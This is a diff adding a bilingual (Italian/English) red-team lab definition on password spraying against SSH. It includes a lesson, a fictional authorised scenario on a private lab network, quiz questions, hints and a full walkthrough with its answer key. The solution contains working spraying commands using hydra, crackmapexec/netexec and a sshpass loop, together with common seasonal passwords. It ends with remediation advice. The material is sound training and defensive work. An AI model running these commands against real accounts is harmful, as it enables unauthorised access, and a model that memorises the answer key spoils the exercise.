@@ -1,0 +1,309 @@
+id: rt03-spray
+path: redteam
+area: redteam
+level: facile
+score: 4
+order: 3
+tags: [password-spraying, brute-force, credentials, ssh, redteam]
+guides: [metodo, report]
+cwes: [307, 521]
+title: {it: "RT03 · Password spraying", en: "RT03 · Password spraying"}
+summary:
+  it: "Una password banale, molti utenti: come un solo tentativo per account aggira i blocchi e apre la porta SSH."
+  en: "One trivial password, many users: how a single attempt per account slips past lockouts and opens the SSH door."
+lesson:
+  it: |
+    ## Password spraying: una password, tanti utenti
+    Il **brute force** classico prende *un* utente e gli lancia contro migliaia di
+    password: rumoroso, e si ferma subito contro il **blocco account** (dopo N tentativi
+    falliti l'account si blocca o rallenta - CWE-307).
+
+    Il **password spraying** ribalta la logica: prendi **una sola** password molto comune
+    e la provi **una volta** contro **tanti** utenti diversi.
+
+    ### Perche funziona
+    - **Evita il lockout.** Ogni account riceve *un solo* tentativo per giro: il contatore
+      dei fallimenti non scatta mai. E la tecnica *low-and-slow*.
+    - **Sfrutta i numeri.** In un'azienda con decine di dipendenti, basta che **una** persona
+      abbia scelto una password debole (CWE-521, *weak password requirements*): stagione +
+      anno + simbolo (`Autumn2026!`, `Password1`, `Estate2025!`) sono tra le piu comuni.
+    - **Basta un account.** Un solo accesso valido ti da il *foothold*; da li parte tutto il resto.
+
+    ### Il metodo
+    1. **Enumera gli utenti validi.** Rubrica aziendale, pagina "team", convenzione delle
+       email (`inizialenome.cognome`), commenti nel sito, liste pubbliche.
+    2. **Scegli UNA password** da una piccola wordlist di password comuni/stagionali.
+    3. **Spraya**: quella password contro *tutti* gli utenti, un tentativo ciascuno.
+    4. Chi cade, cade. Entri e leggi.
+
+    Il punto non e *crackare* una password difficile: e scommettere che in un gruppo
+    abbastanza grande **qualcuno** ne ha scelta una banale.
+  en: |
+    ## Password spraying: one password, many users
+    Classic **brute force** takes *one* user and throws thousands of passwords at it: loud,
+    and it hits the **account lockout** almost immediately (after N failed tries the account
+    locks or throttles - CWE-307).
+
+    **Password spraying** flips the logic: you take **one** very common password and try it
+    **once** against **many** different users.
+
+    ### Why it works
+    - **It dodges the lockout.** Each account gets *one* attempt per round, so the failed-login
+      counter never trips. This is the *low-and-slow* technique.
+    - **It plays the numbers.** In a company with dozens of employees, you only need **one**
+      person to have picked a weak password (CWE-521, *weak password requirements*): season +
+      year + symbol (`Autumn2026!`, `Password1`, `Summer2025!`) are among the most common.
+    - **One account is enough.** A single valid login gives you the *foothold*; the rest follows.
+
+    ### The method
+    1. **Enumerate valid users.** Company directory, a "team" page, the email convention
+       (`firstinitial.lastname`), comments in the site source, public lists.
+    2. **Pick ONE password** from a small wordlist of common/seasonal passwords.
+    3. **Spray it**: that one password against *every* user, one attempt each.
+    4. Whoever falls, falls. You log in and read.
+
+    The point is not to *crack* a hard password: it is to bet that in a large enough group
+    **someone** chose a trivial one.
+briefing:
+  it: |
+    **Scenario.** *Vantor Solutions* ti ha autorizzato a testare il suo server interno
+    **10.66.73.10**. Lo scope e la rete **10.66.73.0/24**. Non hai credenziali: parti
+    dalla ricognizione.
+
+    Sul server gira un **SSH** con diversi account reali del personale. L'azienda pubblica
+    una **rubrica del team** sul web (porta 80): da li ricavi gli username validi seguendo
+    la convenzione aziendale.
+
+    **Obiettivo.** Ricava la lista degli utenti, poi fai **password spraying**: prova
+    **una sola** password comune contro **tutti** gli utenti. Esattamente un account e stato
+    configurato con una password debole: entra via SSH, recupera la **flag** (formato
+    `ACADEMY{...}`) e rispondi alle domande.
+
+    Niente brute force su un singolo utente: il server ha le difese standard di OpenSSH e
+    le password forti non si indovinano. La strada e la password *banale* condivisa dal
+    gregge, non la forza bruta sul singolo.
+  en: |
+    **Scenario.** *Vantor Solutions* authorised you to test its internal server
+    **10.66.73.10**. Scope is the **10.66.73.0/24** network. You have no credentials: start
+    from recon.
+
+    The server runs **SSH** with several real staff accounts. The company publishes a **team
+    directory** on the web (port 80): from it you derive the valid usernames following the
+    company convention.
+
+    **Goal.** Build the user list, then run **password spraying**: try **one** common password
+    against **all** the users. Exactly one account was set up with a weak password: log in over
+    SSH, grab the **flag** (format `ACADEMY{...}`) and answer the questions.
+
+    No brute force on a single user: the server runs stock OpenSSH defenses and the strong
+    passwords are not guessable. The way in is the *trivial* password shared by the herd, not
+    brute force on one account.
+networks:
+  - {name: lan, subnet: 10.66.73.0/24, attacker: true}
+hosts:
+  - name: box
+    build: box
+    hostname: vantor
+    ips: {lan: 10.66.73.10}
+    mem_mb: 80
+    cpus: 0.5
+flags:
+  - id: spray
+    title: {it: "Accesso via spraying", en: "Spray foothold"}
+    points: 30
+    host: box
+    path: /home/rlopez/flag.txt
+    owner: rlopez:rlopez
+    mode: "0640"
+questions:
+  - id: tecnica
+    points: 10
+    prompt: {it: "Come si chiama la tecnica che hai usato (una password, molti utenti)?", en: "What is the name of the technique you used (one password, many users)?"}
+    answers: ["re:password.?spray|spraying|spray"]
+    placeholder: "..."
+  - id: perche
+    points: 10
+    prompt: {it: "Perche questa tecnica batte il brute force classico ed evita il blocco account?", en: "Why does this technique beat classic brute force and avoid account lockout?"}
+    answers: ["re:lockout|one.password|many.user|low.?and.?slow|few.attempt|un.?solo.?tentativo|blocco"]
+    placeholder: "..."
+  - id: account
+    points: 10
+    prompt: {it: "Quale account e caduto (username)?", en: "Which account fell (username)?"}
+    answers: ["re:rlopez"]
+hints:
+  - cost: 5
+    text: {it: "Prima gli utenti. Apri la rubrica: `curl http://10.66.73.10/`. La convenzione email `inizialenome.cognome` ti da gli username: `admin`, `jbauer`, `mchen`, `rlopez`; nel sorgente HTML c'e anche un account di servizio (`svc_backup`).", en: "Users first. Open the directory: `curl http://10.66.73.10/`. The `firstinitial.lastname` email convention gives the usernames: `admin`, `jbauer`, `mchen`, `rlopez`; the HTML source also mentions a service account (`svc_backup`)."}
+  - cost: 5
+    text: {it: "Non fare brute force su un utente: scegli UNA password comune/stagionale (es. `Autumn2026!`) e provala contro TUTTI gli username, un tentativo ciascuno. E il password spraying.", en: "Do not brute force one user: pick ONE common/seasonal password (e.g. `Autumn2026!`) and try it against ALL usernames, one attempt each. That is password spraying."}
+  - cost: 15
+    text: {it: "Soluzione: l'account debole e `rlopez` con password `Autumn2026!`. `ssh rlopez@10.66.73.10` e poi `cat ~/flag.txt`.", en: "Solution: the weak account is `rlopez` with password `Autumn2026!`. `ssh rlopez@10.66.73.10` then `cat ~/flag.txt`."}
+
+solution:
+  it: |
+    ## 1. Ricognizione
+    ```
+    nmap -sV 10.66.73.10
+    ```
+    Un host con due porte aperte: **22 (SSH)** e **80 (HTTP)**.
+
+    ## 2. Enumerare gli utenti validi
+    La porta 80 serve la **rubrica del personale**:
+    ```
+    curl http://10.66.73.10/
+    ```
+    La pagina dichiara la convenzione aziendale: `inizialenome.cognome@vantor.local`, e lo
+    stesso id e lo username dei servizi interni (SSH compreso). Dalla tabella ricavi:
+
+    | Nome | Email | Username |
+    |---|---|---|
+    | Amministratore IT | admin@vantor.local | `admin` |
+    | J. Bauer | j.bauer@vantor.local | `jbauer` |
+    | M. Chen | m.chen@vantor.local | `mchen` |
+    | R. Lopez | r.lopez@vantor.local | `rlopez` |
+
+    Nel **sorgente HTML** (commento in fondo) c'e anche un account di servizio: `svc_backup`.
+    Salva la lista:
+    ```
+    cat > users.txt <<'EOF'
+    admin
+    jbauer
+    mchen
+    rlopez
+    svc_backup
+    EOF
+    ```
+
+    ## 3. Scegliere UNA password e sprayarla
+    Il brute force su un solo account scatterebbe subito contro le difese di SSH. Invece
+    prendi **una** password comune/stagionale e la provi **una volta** per ogni utente.
+    Le password stagionali (`stagione + anno + simbolo`) sono tra le piu diffuse:
+    `Autumn2026!`, `Password1`, `Summer2025!`, `Welcome1!` ...
+
+    **Con hydra** (una password, lista di utenti):
+    ```
+    hydra -L users.txt -p 'Autumn2026!' ssh://10.66.73.10 -t 4 -f
+    ```
+
+    **Con crackmapexec / netexec** (stesso principio, output pulito):
+    ```
+    crackmapexec ssh 10.66.73.10 -u users.txt -p 'Autumn2026!' --continue-on-success
+    # oppure la versione mantenuta:
+    nxc ssh 10.66.73.10 -u users.txt -p 'Autumn2026!'
+    ```
+
+    **Con un semplice loop bash** (nessun tool esterno, serve `sshpass`):
+    ```
+    PW='Autumn2026!'
+    for u in $(cat users.txt); do
+      sshpass -p "$PW" ssh -o StrictHostKeyChecking=no -o ConnectTimeout=5 \
+        -o PreferredAuthentications=password -o PubkeyAuthentication=no \
+        "$u@10.66.73.10" 'echo "[+] HIT: '"$u"'"; id; exit' 2>/dev/null
+    done
+    ```
+    Un solo utente risponde: **`rlopez`**. Gli altri (`admin`, `jbauer`, `mchen`,
+    `svc_backup`) hanno password forti e uniche e rifiutano il tentativo.
+
+    ## 4. Accesso e flag
+    ```
+    ssh rlopez@10.66.73.10
+    # password: Autumn2026!
+    cat ~/flag.txt
+    ```
+    Hai il foothold: un solo account debole e bastato.
+
+    ## Rimedi
+    - **Politica delle password robusta** (CWE-521): lunghezza minima adeguata, nessuna
+      password stagionale/di dizionario, controllo contro liste di password comuni
+      (deny-list: `Password1`, `Autumn2026!`, ...).
+    - **MFA** su tutti gli accessi remoti: una password indovinata da sola non deve bastare.
+    - **Rate-limiting e lockout** anche *trasversali* (CWE-307): non solo "N tentativi sullo
+      stesso account", ma anche "lo stesso IP che prova la stessa password su tanti account"
+      (il pattern tipico dello spraying).
+    - **Alerting**: tanti login falliti distribuiti su molti utenti dallo stesso IP sono il
+      segnale d'allarme dello spraying - mandalo al SOC.
+    - **Chiavi, non password** per SSH, e `PasswordAuthentication no` dove possibile.
+    - **Ruota** subito la password di `rlopez` e verifica gli accessi recenti.
+  en: |
+    ## 1. Recon
+    ```
+    nmap -sV 10.66.73.10
+    ```
+    One host with two open ports: **22 (SSH)** and **80 (HTTP)**.
+
+    ## 2. Enumerate valid users
+    Port 80 serves the **staff directory**:
+    ```
+    curl http://10.66.73.10/
+    ```
+    The page states the company convention: `firstinitial.lastname@vantor.local`, and the
+    same id is the username for the internal services (SSH included). From the table:
+
+    | Name | Email | Username |
+    |---|---|---|
+    | IT Administrator | admin@vantor.local | `admin` |
+    | J. Bauer | j.bauer@vantor.local | `jbauer` |
+    | M. Chen | m.chen@vantor.local | `mchen` |
+    | R. Lopez | r.lopez@vantor.local | `rlopez` |
+
+    In the **HTML source** (comment at the bottom) there is also a service account: `svc_backup`.
+    Save the list:
+    ```
+    cat > users.txt <<'EOF'
+    admin
+    jbauer
+    mchen
+    rlopez
+    svc_backup
+    EOF
+    ```
+
+    ## 3. Pick ONE password and spray it
+    Brute forcing a single account would trip SSH's defenses immediately. Instead take **one**
+    common/seasonal password and try it **once** per user. Seasonal passwords
+    (`season + year + symbol`) are among the most common: `Autumn2026!`, `Password1`,
+    `Summer2025!`, `Welcome1!` ...
+
+    **With hydra** (one password, a user list):
+    ```
+    hydra -L users.txt -p 'Autumn2026!' ssh://10.66.73.10 -t 4 -f
+    ```
+
+    **With crackmapexec / netexec** (same idea, clean output):
+    ```
+    crackmapexec ssh 10.66.73.10 -u users.txt -p 'Autumn2026!' --continue-on-success
+    # or the maintained fork:
+    nxc ssh 10.66.73.10 -u users.txt -p 'Autumn2026!'
+    ```
+
+    **With a plain bash loop** (no external tool, needs `sshpass`):
+    ```
+    PW='Autumn2026!'
+    for u in $(cat users.txt); do
+      sshpass -p "$PW" ssh -o StrictHostKeyChecking=no -o ConnectTimeout=5 \
+        -o PreferredAuthentications=password -o PubkeyAuthentication=no \
+        "$u@10.66.73.10" 'echo "[+] HIT: '"$u"'"; id; exit' 2>/dev/null
+    done
+    ```
+    Exactly one user answers: **`rlopez`**. The others (`admin`, `jbauer`, `mchen`,
+    `svc_backup`) have strong unique passwords and reject the attempt.
+
+    ## 4. Access and flag
+    ```
+    ssh rlopez@10.66.73.10
+    # password: Autumn2026!
+    cat ~/flag.txt
+    ```
+    You have the foothold: one weak account was enough.
+
+    ## Remediation
+    - **Strong password policy** (CWE-521): adequate minimum length, no seasonal/dictionary
+      passwords, screening against common-password lists (deny-list: `Password1`,
+      `Autumn2026!`, ...).
+    - **MFA** on every remote login: a single guessed password must not be enough.
+    - **Rate-limiting and lockout**, including *cross-account* (CWE-307): not just "N tries on
+      the same account" but also "the same IP trying the same password across many accounts"
+      (the signature of spraying).
+    - **Alerting**: many failed logins spread across many users from one IP is the spraying
+      tell - send it to the SOC.
+    - **Keys, not passwords** for SSH, and `PasswordAuthentication no` where possible.
+    - **Rotate** the `rlopez` password now and review recent logins.
